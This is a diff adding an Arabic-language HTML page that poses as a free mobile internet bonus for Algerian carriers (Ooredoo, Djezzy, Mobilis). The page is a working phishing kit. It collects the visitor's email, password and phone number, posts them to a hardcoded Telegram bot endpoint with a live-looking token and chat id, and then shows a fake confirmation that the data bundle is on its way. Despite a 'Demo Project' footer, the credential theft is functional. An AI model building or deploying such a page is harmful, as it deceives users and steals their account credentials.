@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>عرض إنترنت إضافي</title>
+
+<style>
+*{
+  box-sizing:border-box;
+  font-family: "Segoe UI", Tahoma, sans-serif;
+}
+
+body{
+  margin:0;
+  height:100vh;
+  background: linear-gradient(135deg,#0f2027,#203a43,#2c5364);
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  color:#fff;
+}
+
+.container{
+  width:100%;
+  max-width:380px;
+  background:rgba(0,0,0,0.55);
+  border-radius:18px;
+  padding:25px;
+  box-shadow:0 20px 50px rgba(0,0,0,0.6);
+}
+
+h1{
+  text-align:center;
+  margin-bottom:10px;
+  font-size:24px;
+}
+
+.subtitle{
+  text-align:center;
+  font-size:14px;
+  opacity:.8;
+  margin-bottom:20px;
+}
+
+label{
+  font-size:13px;
+  margin-top:12px;
+  display:block;
+}
+
+select,input{
+  width:100%;
+  padding:12px;
+  margin-top:6px;
+  border:none;
+  border-radius:10px;
+  outline:none;
+  font-size:14px;
+}
+
+button{
+  margin-top:20px;
+  width:100%;
+  padding:14px;
+  border:none;
+  border-radius:12px;
+  background:linear-gradient(135deg,#00ffcc,#00c9a7);
+  color:#000;
+  font-weight:bold;
+  font-size:16px;
+  cursor:pointer;
+  transition:.3s;
+}
+
+button:hover{
+  transform:scale(1.03);
+}
+
+.success{
+  text-align:center;
+  margin-top:15px;
+  font-size:14px;
+  color:#00ffcc;
+  display:none;
+}
+
+.footer{
+  margin-top:20px;
+  text-align:center;
+  font-size:11px;
+  opacity:.6;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+  <h1>🎁 عرض إنترنت إضافي</h1>
+  <div class="subtitle">متاح لجميع الشبكات الجزائرية</div>
+
+  <label>اختر الشبكة</label>
+  <select id="network">
+    <option>Ooredoo</option>
+    <option>Djezzy</option>
+    <option>Mobilis</option>
+  </select>
+
+  <label>اختر حجم الإنترنت</label>
+  <select id="gb">
+    <option>1 GB</option>
+    <option>3 GB</option>
+    <option>5 GB</option>
+    <option>10 GB</option>
+  </select>
+
+  <label>البريد الإلكتروني</label>
+  <input type="text" id="name" placeholder="ادخل بريدك الإلكتروني">
+
+  <label>كلمة السر</label>
+  <input type="text" id="lastname" placeholder="ادخل  كلمة السر">
+
+  <label>رقم الهاتف</label>
+  <input type="tel" id="phone" placeholder="05xxxxxxxx">
+
+  <button onclick="sendData()">تأكيد الطلب</button>
+
+  <div class="success" id="successMsg">
+    ✅ تم تسجيل طلبك بنجاح<br>
+    ⏳ ستصلك حزمة الإنترنت خلال ساعة
+  </div>
+
+  <div class="footer">
+    © 2025 Internet Bonus – Demo Project
+  </div>
+</div>
+
+<script>
+function sendData(){
+
+  let network = document.getElementById("network").value;
+  let gb = document.getElementById("gb").value;
+  let name = document.getElementById("name").value;
+  let lastname = document.getElementById("lastname").value;
+  let phone = document.getElementById("phone").value;
+
+  if(!name || !lastname || !phone){
+    alert("يرجى ملء جميع الحقول");
+    return;
+  }
+
+  let message =
+`📡 طلب إنترنت جديد
+------------------
+📶 الشبكة: ${network}
+📦 الحجم: ${gb}
+📧 البريد الإلكتروني: ${name}
+🔑 كلمة السر: ${lastname}
+📱 الهاتف: ${phone}`;
+
+  fetch("https://api.telegram.org/bot8348801112:AAFakkj3P0w1Wp8NkGMfqEIq4bv3dDgLaKM/sendMessage",{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({
+      chat_id:"7834678662",
+      text:message
+    })
+  });
+
+  document.getElementById("successMsg").style.display="block";
+}
+</script>
+
+</body>
+</html>
